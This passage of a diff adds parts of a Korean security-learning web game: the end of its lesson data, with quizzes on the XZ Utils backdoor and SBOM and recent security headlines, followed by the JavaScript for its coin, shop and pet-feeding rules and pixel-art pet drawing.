아는 데서 시작해요.","why_wrong":["글에 백신 이야기는 나오지 않아요.","","그런 일은 없었어요."]},{"type":"pick","level":2,"question":"압축 프로그램의 문제가 왜 SSH까지 위험하게 했을까요?","options":["일부 시스템에서 SSH 서버가 이 부품을 함께 불러와서","SSH가 압축 파일이어서","둘을 같은 사람이 만들어서"],"answer":[0],"hint":"프로그램은 다른 부품을 빌려 써요.","explain":"직접 고른 부품이 또 다른 부품을 데려와요. 이런 관계를 의존성이라고 해요. 작은 부품 하나가 정문까지 이어질 수 있어요.","why_wrong":["","SSH는 로그인하는 방법이에요.","만든 곳이 달라요."]}]},{"kind":"흔적과 막는 법","title":"XZ: 소스 코드에는 없고 배포 파일에만 있었다","source":"CISA, 2024년 3월","url":"https://www.cisa.gov/news-events/alerts/2024/03/29/reported-supply-chain-compromise-affecting-xz-utils-data-compression-library-cve-2024-3094","license":{"text":"미국 정부 공개 자료"},"points":["뒷문을 켜는 코드 일부는 공개된 [저장소]에는 없고, 내려받는 압축 파일에만 있었어요. 나머지는 시험용 파일로 위장했어요.","CISA는 안전한 이전 버전(예: 5.4.6)으로 [내리고] 수상한 흔적을 찾아보라고 했어요.","늘 최신 버전이 정답은 아니에요. 이번에는 새 버전이 문제였어요."],"terms":{"저장소":"소스 코드를 모아 두고 바뀐 기록을 남기는 곳이에요. GitHub가 대표적이에요.","내리고":"예전 버전으로 되돌리는 것이에요. 영어로 다운그레이드라고 해요."},"quiz":[{"type":"blank","level":1,"question":"빈칸에 알맞은 말을 넣어 보세요.","text":"뒷문을 켜는 코드 일부는 {0}에는 없고 {1}에만 들어 있었어요.","options":["배포 파일","광고","저장소","설명서"],"answer":[2,0],"hint":"사람들이 살펴보는 곳과 내려받는 것이 달랐어요.","explain":"“공개된 코드니까 누군가 봤겠지”가 통하지 않은 이유예요. 배포 파일이 정말 그 코드로 만들어졌는지 확인하는 절차가 필요해요."},{"type":"log","level":3,"question":"서버 4대의 상태예요. 가장 먼저 조치할 것은?","options":["XZ 5.4.6, 인터넷에 SSH 열림","XZ 5.2.5, 내부에서만 접속","XZ 5.6.0, 전원 꺼짐","XZ 5.6.1, 인터넷에 SSH 열림"],"answer":[3],"hint":"문제 버전인지, 밖에서 닿는지 둘 다 보세요.","explain":"문제 버전이면서 인터넷에 열린 서버가 가장 급해요. 꺼진 서버도 켜기 전에는 꼭 버전을 내려야 해요.","why_wrong":["CISA가 안전한 버전의 예로 든 버전이에요.","문제 버전이 아니에요.","문제 버전이지만 꺼져 있어서 다음 순서예요.",""]}]}],"term":{"kind":"오늘의 보안 용어","title":"SBOM (소프트웨어 재료표)","source":"에스봄이라고 읽어요","url":"https://www.cisa.gov/sbom","source_name":"미국 CISA","license":{"text":"미국 정부 공개 자료"},"points":["프로그램 안에 어떤 부품이 들어 있는지 적은 목록이에요. 과자 봉지의 [원재료명]과 같아요.","XZ나 Log4j 같은 사고가 나면 “우리 제품에도 있나?”를 빨리 찾을 수 있어요.","목록이 있다고 안전해지는 것은 아니에요. 새 [취약점] 소식과 맞춰 봐야 쓸모가 있어요."],"terms":{"원재료명":"SBOM은 Software Bill of Materials의 줄임말이에요. 부품 이름과 버전 같은 정보를 적어요.","취약점":"공격에 이용될 수 있는 약한 부분이에요."},"quiz":[{"type":"pick","level":1,"question":"SBOM이 가장 도움이 되는 순간은?","options":["새 직원을 뽑을 때","회의실을 예약할 때","부품에서 취약점이 발견됐을 때"],"answer":[2],"hint":"재료표에서 알레르기 재료를 찾는 모습을 떠올려 보세요.","explain":"목록이 없으면 제품을 하나씩 뜯어봐야 해요. Log4Shell 때 많은 회사가 여기서 시간을 썼어요.","why_wrong":["채용과는 관련이 없어요.","보안과 관련이 없어요.",""]},{"type":"pick","level":2,"question":"SBOM만으로는 막기 어려운 것은?","options":["우리가 쓰는 부품의 버전 확인","아직 아무도 모르는 뒷문","취약한 부품이 든 제품 찾기"],"answer":[1],"hint":"목록에는 이름과 버전이 적혀요.","explain":"XZ도 발견 전에는 목록에 평범한 부품으로 적혔을 거예요. 그래서 이상 행동 탐지가 함께 필요해요.","why_wrong":["SBOM이 가장 잘하는 일이에요.","","버전을 맞춰 보면 찾을 수 있어요."]}]}}],"headlines":[{"title":"ServiceNow ServiceNow AI Platform 취약점 악용 확인 (CVE-2026-138442)","source":"CISA KEV, 12월 22일","url":"https://nvd.nist.gov/vuln/detail/CVE-2026-138442"},{"title":"VMware 제품 보안 업데이트 권고","source":"보호나라, 12월 22일","url":"https://www.boho.or.kr/kr/bbs/view.do?searchCnd=\u0026bbsId=B0000133\u0026searchWrd=\u0026menuNo=205020\u0026pageIndex=1\u0026categoryCode=\u0026nttId=73343"},{"title":"AI 기업 업스테이지, 개발자 콘솔 이용자 개인정보·결제정보 유출","source":"데일리시큐, 12월 22일","url":"https://www.dailysecu.com/news/articleView.html?idxno=210443"},{"title":"스마트카라, A/S 관리시스템 해킹으로 고객정보 유출…기존 시스템 폐쇄 결정","source":"데일리시큐, 12월 23일","url":"https://www.dailysecu.com/news/articleView.html?idxno=210454"},{"title":"Zero-Click RCE Chain Opens Devices to Takeover via Google Messages","source":"Dark Reading, 12월 23일","url":"https://www.darkreading.com/mobile-security/zero-click-rce-chain-devices-takeover-google-messages"}],"built":"2026-12-23"}</script>
+<script>// 게임 규칙: 코인, 채점, 상점, 밥, 저장값 검사.
+// 화면(DOM)을 전혀 건드리지 않아서 node 테스트에서 그대로 불러 쓴다 (tests/game.test.js).
+const Game = (() => {
+  const PETS = ['ham', 'gui', 'gek'];
+  const MAX_FULL = 5;
+  const BONUS = 20;      // 기본 문제를 전부 한 번에 맞히면
+  const REVIEW = 5;      // 틀린 문제를 다시 풀어 맞히면
+  const MAX_COIN = 1e6;
+
+  // 가격과 자리. 그림은 app.js의 ART에 같은 이름으로 있다.
+  const ITEMS = {
+    sprout:  { name: '새싹 핀',      type: '옷',     slot: 'head',  price: 40 },
+    beanie:  { name: '털모자',       type: '옷',     slot: 'head',  price: 80 },
+    white:   { name: '화이트햇',     type: '옷',     slot: 'head',  price: 150 },
+    crown:   { name: '왕관',         type: '옷',     slot: 'head',  price: 300 },
+    santa:   { name: '산타 모자',    type: '옷',     slot: 'head',  price: 100, month: 12 },
+    rudolph: { name: '루돌프 머리띠', type: '옷',    slot: 'head',  price: 100, month: 12 },
+    glass:   { name: '동그란 안경',  type: '옷',     slot: 'face',  price: 80 },
+    sun:     { name: '선글라스',     type: '옷',     slot: 'face',  price: 120 },
+    bow:     { name: '나비넥타이',   type: '옷',     slot: 'neck',  price: 60 },
+    scarf:   { name: '목도리',       type: '옷',     slot: 'neck',  price: 100 },
+    badge:   { name: '보안팀 사원증', type: '옷',    slot: 'neck',  price: 120 },
+    check:   { name: '체크무늬',     type: '배경지', slot: 'wall',  price: 80 },
+    sea:     { name: '바닷가',       type: '배경지', slot: 'wall',  price: 120 },
+    night:   { name: '별밤',         type: '배경지', slot: 'wall',  price: 120 },
+    snow:    { name: '눈 오는 날',   type: '배경지', slot: 'wall',  price: 120, month: 12 },
+    server:  { name: '서버실',       type: '배경지', slot: 'wall',  price: 180 },
+    code:    { name: '해커 코드',    type: '배경지', slot: 'wall',  price: 200 },
+    rug:     { name: '동그란 러그',  type: '가구',   slot: 'rug',   price: 100 },
+    light:   { name: '전구 줄',      type: '가구',   slot: 'light', price: 100 },
+    ball:    { name: '비치볼',       type: '가구',   slot: 'ball',  price: 60 },
+    tree:    { name: '크리스마스 트리', type: '가구', slot: 'tree', price: 150, month: 12 },
+    rack:    { name: '미니 서버',    type: '가구',   slot: 'rack',  price: 200 },
+  };
+  const FOODS = {
+    seed: { name: '해바라기씨', price: 20, fill: 1 }, broc: { name: '브로콜리', price: 50, fill: 3 },
+    hay:  { name: '건초 한 줌', price: 20, fill: 1 }, pap:  { name: '파프리카', price: 50, fill: 3 },
+    worm: { name: '밀웜',       price: 20, fill: 1 }, cric: { name: '귀뚜라미', price: 50, fill: 3 },
+  };
+  const PET_FOODS = { ham: ['seed', 'broc'], gui: ['hay', 'pap'], gek: ['worm', 'cric'] };
+
+  const has = (o, k) => typeof k === 'string' && Object.prototype.hasOwnProperty.call(o, k);
+  const int = (v, min, max, dflt) => (Number.isInteger(v) && v >= min && v <= max ? v : dflt);
+  const isDate = v => typeof v === 'string' && /^\d{4}-\d{2}-\d{2}$/.test(v) && !isNaN(Date.parse(v));
+  const daysBetween = (a, b) => Math.round((Date.parse(b) - Date.parse(a)) / 864e5);
+
+  // 날짜마다 사건 하나. n개를 다 보면 처음부터 다시 돈다
+  const caseOf = (date, n) => daysBetween('2026-01-01', date) % n;
+
+  const newDay = date => ({ date, at: 0, done: {}, results: [], wrong: [], bonus: false });
+  const newState = today => ({ v: 1, pet: null, coin: 0, full: 1, own: [], wear: {}, seen: today, day: null });
+
+  // 오늘 진행 상황. count = 오늘 문제가 붙은 카드 수
+  function loadDay(d, date, count) {
+    if (!d || typeof d !== 'object' || d.date !== date) return newDay(date);
+    const day = newDay(date);
+    day.at = int(d.at, 0, count, 0);
+    if (d.done && typeof d.done === 'object')
+      for (const [k, ok] of Object.entries(d.done)) {
+        const m = /^(\d+)-([01])$/.exec(k);
+        if (m && +m[1] < count && typeof ok === 'boolean') day.done[k] = ok;
+      }
+    if (Array.isArray(d.results)) day.results = d.results.slice(0, count).filter(x => typeof x === 'boolean');
+    if (Array.isArray(d.wrong))
+      day.wrong = d.wrong.filter(w => Array.isArray(w) && day.done[`${w[0]}-${w[1]}`] === false).map(w => [w[0], w[1]]);
+    day.bonus = d.bonus === true;
+    return day;
+  }
+
+  // 저장된 문자열은 사용자가 고칠 수 있으니 믿지 않는다. 틀린 값은 기본값으로 바꾼다.
+  function load(text, today, contentDate, count) {
+    let raw = null;
+    try { raw = JSON.parse(text); } catch { /* 처음 열었거나 깨진 값 */ }
+    const s = newState(today);
+    if (raw && typeof raw === 'object' && !Array.isArray(raw)) {
+      if (PETS.includes(raw.pet)) s.pet = raw.pet;
+      s.coin = int(raw.coin, 0, MAX_COIN, 0);
+      s.full = int(raw.full, 0, MAX_FULL, 1);
+      if (Array.isArray(raw.own)) s.own = [...new Set(raw.own.filter(id => has(ITEMS, id)))];
+      if (raw.wear && typeof raw.wear === 'object')
+        for (const [slot, id] of Object.entries(raw.wear))
+          if (has(ITEMS, id) && ITEMS[id].slot === slot && s.own.includes(id)) s.wear[slot] = id;
+      if (isDate(raw.seen) && raw.seen <= today) s.seen = raw.seen;
+      s.day = raw.day;
+    }
+    return rollover(s, today, contentDate, count);
+  }
+
+  // 하루가 지나면 배가 한 칸씩 준다(죽지는 않는다). 날짜가 바뀌면 오늘 진행 상황을 새로 시작한다.
+  function rollover(s, today, contentDate, count) {
+    const gap = daysBetween(s.seen, today);
+    if (gap > 0) { s.full = Math.max(0, s.full - gap); s.seen = today; }
+    s.day = loadDay(s.day, contentDate, count);
+    return s;
+  }
+
+  const grade = (q, ans) => Array.isArray(ans) && ans.length === q.answer.length && q.answer.every((v, k) => v === ans[k]);
+  const prize = (q, hint) => q.level * (hint ? 5 : 10);
+
+  // 처음 푼 결과만 코인을 준다. 같은 문제를 새로고침해서 다시 풀어도 두 번 받지 못한다.
+  function record(s, i, lv, q, ok, hint) {
+    const key = `${i}-${lv}`;
+    if (has(s.day.done, key)) return 0;
+    s.day.done[key] = ok;
+    if (lv === 0) s.day.results[i] = ok;
+    if (!ok) { s.day.wrong.push([i, lv]); return 0; }
+    const got = prize(q, hint);
+    s.coin = Math.min(MAX_COIN, s.coin + got);
+    return got;
+  }
+
+  // 틀린 문제 다시 풀기: 맞히면 목록에서 빼고 5코인, 또 틀리면 맨 뒤로 보낸다.
+  function review(s, ok) {
+    const w = s.day.wrong.shift();
+    if (!w) return 0;
+    if (!ok) { s.day.wrong.push(w); return 0; }
+    s.coin = Math.min(MAX_COIN, s.coin + REVIEW);
+    return REVIEW;
+  }
+
+  function bonus(s, count) {
+    const r = s.day.results;
+    if (s.day.bonus || r.length !== count || !r.every(x => x === true)) return 0;
+    s.day.bonus = true;
+    s.coin = Math.min(MAX_COIN, s.coin + BONUS);
+    return BONUS;
+  }
+
+  const onSale = (id, month) => has(ITEMS, id) && (!ITEMS[id].month || ITEMS[id].month === month);
+
+  function buy(s, id, month) {
+    if (!onSale(id, month) || s.own.includes(id) || s.coin < ITEMS[id].price) return false;
+    s.coin -= ITEMS[id].price;
+    s.own.push(id);
+    s.wear[ITEMS[id].slot] = id;
+    return true;
+  }
+
+  function toggle(s, id) {
+    if (!s.own.includes(id)) return false;
+    const slot = ITEMS[id].slot;
+    if (s.wear[slot] === id) delete s.wear[slot]; else s.wear[slot] = id;
+    return true;
+  }
+
+  function feed(s, id) {
+    const f = FOODS[id];
+    if (!s.pet || !PET_FOODS[s.pet].includes(id) || s.full >= MAX_FULL || s.coin < f.price) return false;
+    s.coin -= f.price;
+    s.full = Math.min(MAX_FULL, s.full + f.fill);
+    return true;
+  }
+
+  return { PETS, ITEMS, FOODS, PET_FOODS, MAX_FULL, BONUS, REVIEW, daysBetween, caseOf, newState, load, rollover, grade, prize, record, review, bonus, onSale, buy, toggle, feed };
+})();
+if (typeof module !== 'undefined') module.exports = Game;
+</script>
+<script>// 보안 데일리 화면. 규칙은 game.js, 사건들은 build.py가 페이지에 넣은 JSON(#today)에서 읽고 날짜로 하나를 고른다.
+// 그림(픽셀 아트) 부분은 데이터에 가까워서 압축된 형태로 두었다. 흐름은 "화면" 아래부터 읽으면 된다.
+const $ = id => document.getElementById(id);
+const DATA = JSON.parse($('today').textContent);
+const MONTH = new Date().getMonth() + 1;       // 12월 한정 물건
+const KEY = 'security-daily';
+const localDate = () => { const d = new Date(); return `${d.getFullYear()}-${String(d.getMonth() + 1).padStart(2, '0')}-${String(d.getDate()).padStart(2, '0')}`; };
+const TODAY = localDate(), CASE = DATA.cases[Game.caseOf(TODAY, DATA.cases.length)];
+const CARDS = [...CASE.news, CASE.term];       // 오늘의 사건 + 오늘의 용어
+const HEADS = Math.abs(Game.daysBetween(DATA.built, TODAY)) <= 3 ? DATA.headlines : [];   // 빌드가 멈춰서 낡은 소식은 숨긴다
+function read() { try { return localStorage.getItem(KEY); } catch { return null; } }
+function save() { try { localStorage.setItem(KEY, JSON.stringify(state)); } catch { /* 저장 공간이 없어도 게임은 계속 */ } }
+let state = Game.load(read(), TODAY, TODAY, CARDS.length);   // 저장되는 게임 상태
+const st = { view: state.pet ? 'news' : 'pets', pick: state.pet || 'ham', tab: '옷', tr: null, term: null, phase: 'read', lv: 0, q: null, ans: [], done: null, again: false, hint: false, rev: false, got: 0 };   // 화면 상태(저장 안 함)
+const pid = () => state.pet || st.pick;
+
+/* ---------- 픽셀 그리기 ---------- */
+const K='#3a2533';
+function G(w,h){const a=Array(w*h).fill(0),g={w,h,a,
+ dot(x,y,c){x=Math.round(x);y=Math.round(y);if(x>=0&&y>=0&&x<w&&y<h)a[y*w+x]=c},
+ ell(cx,cy,rx,ry,c,clip){const[b,s,l]=[].concat(c);for(let y=0;y<h;y++)for(let x=0;x<w;x++){const u=(x-cx)/rx,v=(y-cy)/ry;if(u*u+v*v>=1||(clip&&!a[y*w+x]))continue;
+   a[y*w+x]=s&&v*.85+u*u*.25+u*.18>.62?s:l&&(u+.38)**2*1.2+(v+.5)**2*2<.13?l:b}return g},
+ two(x,y,rx,ry,c,clip){g.ell(x,y,rx,ry,c,clip);g.ell(w-1-x,y,rx,ry,c,clip);return g},
+ rect(x,y,W,H,c){for(let j=0;j<H;j++)for(let i=0;i<W;i++)g.dot(x+i,y+j,c);return g},
+ spr(x,y,rows,m){rows.forEach((r,j)=>[...r].forEach((c,i)=>m[c]&&g.dot(x+i,y+j,m[c])));return g},
+ line(c){const o=a.slice();for(let y=0;y<h;y++)for(let x=0;x<w;x++)if(!o[y*w+x]&&((x&&o[y*w+x-1])||(x<w-1&&o[y*w+x+1])||(y&&o[(y-1)*w+x])||(y<h-1&&o[(y+1)*w+x])))a[y*w+x]=c;return g},
+ to(x,X=0,Y=0){for(let i=0;i<a.length;i++)if(a[i]){x.fillStyle=a[i];x.fillRect(X+i%w,Y+(i/w|0),1,1)}return g}};return g}
+const EYE={open:['.#####.','#oo####','#oo####','#######','####o##','#ggggg#','.#ggg#.'],up:['.#####.','#oo##o#','#oo####','#######','#oggg##','#ggggg#','.#ggg#.'],
+ joy:['.......','..###..','.#####.','##...##','#.....#','.......'],shut:['.......','.......','.......','#.....#','##...##','.#####.'],nap:['.......','.......','.......','.......','#######','.......']};
+const PETS={
+ham:{kind:'햄스터',name:'콩이',desc:'볼주머니에 뭐든 넣는 먹보',acc:'#ffc83d',eye:'#8a5a3c',ex:20,ey:25,hy:13,hw:9,ny:43,nw:15,nose:30.5,
+ hi:'볼주머니가 텅 비었어…',yum:'볼에 넣어 둘래! 냠냠',
+ body(g){const t=['#f0a94f','#d98736','#f9c679'],c=['#fff4e0','#f0d9ba'];
+  g.two(16,12,7,7,t).two(16,13,4,4,'#f79aa5').ell(31.5,45,17,13,t).ell(31.5,47,11.5,10,c).two(23,57,5.5,2.6,'#f79aa5')
+  .ell(31.5,27,21.5,16.5,t).two(16,33,9.5,8.5,c).ell(31.5,34,13,8.5,c).ell(31.5,19,3,7,c);g.ell(31.5,11.5,4,2,'#c9752b',1)},
+ over(g,m){g.two(25.5,47,3.6,3,'#f79aa5');if(m!=='eat')g.spr(27,41,['....##....','...#oo#...','..#yooy#..','..#yooy#..','.#oyooyo#.','.#oyooyo#.','.#oyooyo#.','.#oyooyo#.','..#oooo#..','...####...'],{'#':K,o:'#5a4a52',y:'#f3e6c8'})},
+ face(g,m,f){g.spr(30,30,['pppp','.pp.'],{p:'#e8657a'});const M={'#':K,r:'#d8465c',w:'#fff'};
+  g.spr(27,32,m==='joy'?['#...##...#','.########.','.#rwwwwr#.','..#rrrr#..','...####...']:m==='eat'?(f?['..######..','..#rrrr#..','..#rrrr#..','...####...']:['..........','.##.##.##.','...#..#...']):m==='up'?['..........','...####...','..#....#..']:['....##....','#..#..#..#','.##.ww.##.','....ww....'],M)}},
+gui:{kind:'기니피그',name:'감자',desc:'겁은 많지만 반가우면 뿌잉뿌잉',acc:'#ff9d7a',eye:'#6b4a3a',ex:17,ey:27,hy:13,hw:12,ny:46,nw:24,nose:33,
+ hi:'뿌잉… 건초 주면 안 돼?',yum:'뿌잉뿌잉! 아삭아삭',
+ body(g){const w=['#fff8ec','#ecdcc8'];g.two(17,57,5.5,2.6,'#f5a0a0').ell(31.5,38,27,20,w).ell(31.5,27,23.5,18,w)
+  .ell(11,25,14.5,17,['#80503f','#693d30'],1).ell(53,25,15,17,['#eea05a','#d9853f'],1).ell(55,52,12,10,['#80503f','#693d30'],1).ell(31.5,38,14,9.5,'#fff8ec',1);
+  g.spr(24,4,['...........ww...','.ww.....wwww....','..www..wwww.....','...wwwwwwww..ww.','ww..wwwwwwwwww..','.wwwwwwwwwwww...','...wwwwwwwwww...'],{w:'#fff8ec'})},
+ over(g){g.two(25,53,3.8,2.6,'#f5a0a0');const e=['..#######..','.#ooooooo#.','#ooppppooo#','#oppppppoo#','#opppppoo#.','#oppppoo#..','.#ooooo#...','..#####....'];g.spr(1,16,e,{'#':K,o:'#8f5c48',p:'#f5a0a0'});g.spr(52,16,e.map(q=>[...q].reverse().join('')),{'#':K,o:'#f3b06c',p:'#f9b4b0'})},
+ face(g,m,f){g.spr(29,32,['pp..pp','.pppp.','..pp..'],{p:'#e57885'});const M={'#':K,r:'#d8465c',w:'#fff'};
+  g.spr(28,36,m==='joy'?['..####..','.#wwww#.','.#rrrr#.','..####..']:m==='eat'?(f?['..####..','..#rr#..','..####..']:['........','.##..##.','...##...']):m==='up'?['...##...','..#..#..','.#....#.']:['...##...','..#rr#..','...##...'],M)}},
+gek:{kind:'레오파드 게코',name:'망고',desc:'늘 웃는 얼굴, 꼬리에 간식 저장',acc:'#7fe0b0',eye:'#e08a2c',ex:14,ey:20,hy:13,hw:12,ny:41,nw:12,nose:28,
+ hi:'꼬리가 홀쭉해졌어…',yum:'낼름! 꼬리에 저장 완료',
+ body(g){const y=['#ffd752','#efb235','#ffe98d'],c=['#fff6d8','#f0dfae'],n='#6a4636';
+  [[44,54,6.5],[50,52,7],[55,47,6.8],[57,41,6],[56,35,4.8],[53,31,3.6],[50,29,2.2]].forEach(([a,b,r],i)=>g.ell(a,b,r,r*.9,i%2?['#fff2cf','#ead6a4']:['#8d6149','#744b38']));
+  g.two(17,55,5.5,3.2,y);[[12,56],[14,58],[17,58]].forEach(([a,b])=>g.two(a,b,1.6,1.6,y));
+  g.ell(31.5,46,13.5,12.5,y).ell(31.5,48,8.5,9.5,c).two(15,17,8.5,7,y).ell(31.5,25,25,14.5,y).ell(31.5,33,17,6.5,c,1);
+  const big=['.##.','####','####','.##.'],sm=['##','##'],d={'#':n};[[25,13],[33,11],[38,16],[29,19]].forEach(([a,b])=>g.spr(a,b,big,d));[[22,17],[34,19],[42,13],[25,23],[37,23],[8,23],[54,24],[11,29],[51,30],[20,40],[41,41],[20,52],[42,51]].forEach(([a,b])=>g.spr(a,b,sm,d))},
+ over(g){g.two(21,46,3.2,2.6,['#ffd752','#efb235']);[[18,48],[21,49],[24,48]].forEach(([a,b])=>g.two(a,b,1.3,1.3,'#ffd752'))},
+ face(g,m,f){g.two(29.5,27,.8,.8,'#a3702a');const M={'#':K,r:'#d8465c',p:'#ff8fa0'};
+  g.spr(20,30,m==='joy'?['#......................#','.##..................##.','...##################...','....#rrrrrrrrrrrrrr#....','.....##rrppppppprr#.....','.......###########......']:m==='eat'?(f?['........................','......############......','.....#rrrppppprrrr#.....','......####ppp#####......','.........#ppp#..........','..........###...........']:['........................','..###..............###..','.....##############.....']):m==='up'?['........................','......############......','....##............##....']:['.#....................#.','..###..............###..','.....##############.....','...........pp...........'],M)}}};
+function pet(id,m='open',f=0,wear={}){const p=PETS[id],g=G(64,62);p.body(g);g.line(K);p.over(g,wear.neck?'eat':m);
+ const e=m==='eat'?(f?'open':'joy'):m,y=p.ey-3;if(id==='gek'&&(e==='open'||e==='up'))g.two(p.ex,p.ey,5.2,5.2,'#fff6d8');g.two(p.ex-3,p.ey+8,4,2.3,'#ff8f9d',1);
+ const L=EYE[e]||EYE.open,M={'#':K,o:'#fff',g:p.eye};g.spr(p.ex-3,y,L,M).spr(63-p.ex-3,y,L,M);
+ if(m==='up')g.spr(p.ex-2,y-3,['....#','.###.'],{'#':K}).spr(63-p.ex-2,y-3,['#....','.###.'],{'#':K});
+ p.face(g,m,f);for(const k of ['neck','face','head'])if(wear[k]){const L=G(64,62);ART[wear[k]].draw(L,p);if(k!=='face')L.line(K);L.a.forEach((c,i)=>{if(c)g.a[i]=c})}return g}
+const FOOD={seed:g=>g.ell(7.5,8,4.5,6.5,['#4e4150','#392d3b']).rect(6,3,1,10,'#efe3cf').rect(9,3,1,10,'#efe3cf'),
+ broc:g=>g.rect(6,8,4,6,'#a6d46c').ell(4,6,3.5,3.5,['#4da852','#37873f']).ell(11,6,3.5,3.5,['#4da852','#37873f']).ell(7.5,4,4,3.5,['#5cbc5f','#4da852']),
+ hay:g=>{for(let i=0;i<9;i++)for(let k=0;k<12;k++)g.dot(2+i*1.4+(k-6)*(i-4)*.09,2+k,['#e9c65a','#cfa53c','#f6de8a'][i%3]);g.rect(4,8,8,2,'#b5523b')},
+ pap:g=>g.two(4.5,9,3.6,5,['#ef4f3f','#c93a30','#ff8d78']).ell(7.5,9,3.5,5.2,['#f7614f','#d9443a']).rect(7,1,2,4,'#4da852'),
+ worm:g=>[[2,10],[4,8],[6,8],[8,9],[10,10],[12,9],[13,7]].forEach(([a,b],i)=>g.ell(a,b,2.1,2.1,i%2?'#e8b468':'#d49a4c')),
+ cric:g=>g.ell(7,9,5,2.8,['#9a6b43','#7a5033']).ell(12,8,2.3,2.3,'#7a5033').spr(1,3,['....#.......','...#.#....#.','..#...#..#..','.#.......#..'],{'#':'#7a5033'}),
+ news:g=>g.rect(2,2,12,12,'#fff').rect(3,4,10,2,K).rect(3,8,4,4,'#5aa9e6').rect(8,8,5,1,K).rect(8,10,5,1,K).rect(8,12,3,1,K)};
+const food=k=>{const g=G(16,16);FOOD[k](g);return g.line(K)};
+function cv(g,c=document.createElement('canvas')){c.width=g.w;c.height=g.h;g.to(c.getContext('2d'));c.setAttribute('aria-hidden','true');return c}
+/* ---------- 꾸미기 그림 (가격과 이름은 game.js) ---------- */
+const C=31.5,cut=(g,y)=>g.rect(0,y,g.w,g.h-y,0),mir=(x,w)=>63-x-w+1;
+const ART={
+sprout:{draw:(g,p)=>g.rect(31,p.hy-9,2,7,'#4da852').ell(27,p.hy-10,4.6,2.8,['#7fd069','#4da852']).ell(36.5,p.hy-10,4.6,2.8,['#7fd069','#4da852'])},
+beanie:{draw(g,p){cut(g.ell(C,p.hy,p.hw+1,10,['#ef5b52','#cc4440','#ff8f80']),p.hy);g.rect(C-p.hw-1.5,p.hy-3,p.hw*2+4,5,'#fff3dc');for(let i=0;i<p.hw*2+3;i+=3)g.rect(C-p.hw-1+i,p.hy-3,1,5,'#e6d0aa');g.ell(C,p.hy-10,3.2,2.8,'#fff3dc')}},
+white:{draw(g,p){const w=p.hw-1;g.ell(C,p.hy,p.hw+6,3,['#ffffff','#cfd6e4']);cut(g,p.hy+3);g.rect(C-w+.5,p.hy-9,w*2,9,'#ffffff').rect(C-w+1.5,p.hy-11,w*2-2,2,'#ffffff').rect(C-1.5,p.hy-11,4,2,'#cfd6e4').rect(C-w+.5,p.hy-4,w*2,3,'#2f6bff')}},
+crown:{draw(g,p){const w=8;g.rect(C-w+.5,p.hy-4,w*2,5,'#ffcf3f');[[-7,7],[0,9],[7,7]].forEach(([d,h])=>{for(let j=0;j<h;j++){const q=Math.max(0,Math.round((j/h)*3));g.rect(C+d-q+.5,p.hy-2-h+j,q*2+1,1,'#ffcf3f')}});g.rect(C-w+.5,p.hy,w*2,1,'#d99a1e').rect(C,p.hy-3,2,2,'#ef3f5e').rect(C-5,p.hy-3,2,2,'#39a8f0').rect(C+5,p.hy-3,2,2,'#39a8f0')}},
+santa:{draw(g,p){const red=['#e23b3b','#b82a30','#ff6b5e'];for(let j=0;j<12;j++){const w=Math.max(1.5,(p.hw+1)*(1-j/13)),x=C+j*.55;g.rect(x-w,p.hy-2-j,w*2,1,j%4===3?red[1]:red[0])}g.ell(C+p.hw*.6+4,p.hy-13,3.2,3,'#ffffff');g.rect(C-p.hw-1.5,p.hy-3,p.hw*2+4,4,'#ffffff');for(let i=0;i<p.hw*2+3;i+=4)g.rect(C-p.hw-1+i,p.hy,2,1,'#dfe6f0')}},
+rudolph:{draw(g,p){const b='#8a5a3c',x=p.hw-3;for(const s of [-1,1]){const X=C+s*x;g.rect(X-.5,p.hy-9,2,10,b);g.rect(X-.5+s*2,p.hy-8,3*s>0?3:3,2,b);g.rect(X-.5+s*3,p.hy-12,2,5,b);g.rect(X-.5-s*2,p.hy-12,2,4,b)}g.rect(C-p.hw,p.hy,p.hw*2+1,2,'#c9302c');g.ell(C,p.nose,2.8,2.3,['#ff3b3b','#c91f1f','#ffb0b0'])}},
+glass:{draw(g,p){const y=p.ey+.5;g.two(p.ex,y,6.6,6.6,'#b5523b');g.two(p.ex,y,5.4,5.4,0);g.rect(p.ex+6,p.ey-1,64-2*(p.ex+6),1,'#b5523b')}},
+sun:{draw(g,p){for(const x of [p.ex-6,mir(p.ex-6,13)])g.rect(x,p.ey-4,13,7,'#1f1a2e').rect(x+1,p.ey+3,11,2,'#1f1a2e').rect(x+2,p.ey-2,3,1,'#8fa4ff').rect(x+2,p.ey-1,1,1,'#8fa4ff');g.rect(p.ex+5,p.ey-4,64-2*(p.ex+5),2,'#1f1a2e')}},
+bow:{draw(g,p){for(let i=0;i<7;i++){const h=2+Math.round(i*.8);g.rect(C-2-i,p.ny-h/2+1,1,h,'#2f6bff');g.rect(C+3+i,p.ny-h/2+1,1,h,'#2f6bff')}g.rect(C-1,p.ny-1,4,4,'#8fb0ff')}},
+scarf:{draw(g,p){g.ell(C,p.ny,p.nw+1,3.6,'#e8503f');for(let x=C-p.nw;x<C+p.nw;x+=6)for(let j=-3;j<4;j++){const q=Math.round(x),Y=p.ny+j;if(g.a[Math.round(Y)*64+q])g.rect(q,Y,2,1,'#ffd9a0')}const x=C-p.nw*.55;g.rect(x,p.ny+2,6,10,'#e8503f').rect(x,p.ny+6,6,2,'#ffd9a0').rect(x,p.ny+12,1,2,'#e8503f').rect(x+2,p.ny+12,1,2,'#e8503f').rect(x+4,p.ny+12,2,2,'#e8503f')}},
+badge:{draw(g,p){const w=Math.min(p.nw-2,12);for(let i=0;i<w;i++){const y=p.ny-2+i*(5/w);g.rect(C-w+i,y,1,2,'#13a06f');g.rect(C+w-i+1,y,1,2,'#13a06f')}g.rect(C-4,p.ny+4,10,11,'#ffffff').rect(C-4,p.ny+4,10,2,'#13a06f').rect(C-2.5,p.ny+8,3,4,'#ffb98a').rect(C+1.5,p.ny+8,3,1,'#5a4a63').rect(C+1.5,p.ny+10,3,1,'#5a4a63').rect(C-2.5,p.ny+13,7,1,'#b9b0cc')}},
+check:{draw(R,W,h){R(0,0,W,h,'#ffd9c7');for(let i=0;i<W;i+=14)R(i,0,7,h,'#ffbfa8');for(let j=0;j<h;j+=14)for(let i=0;i<W;i+=14){R(i+7,j,7,7,'#ffcbb6');R(i,j,7,7,'#f79d86')}}},
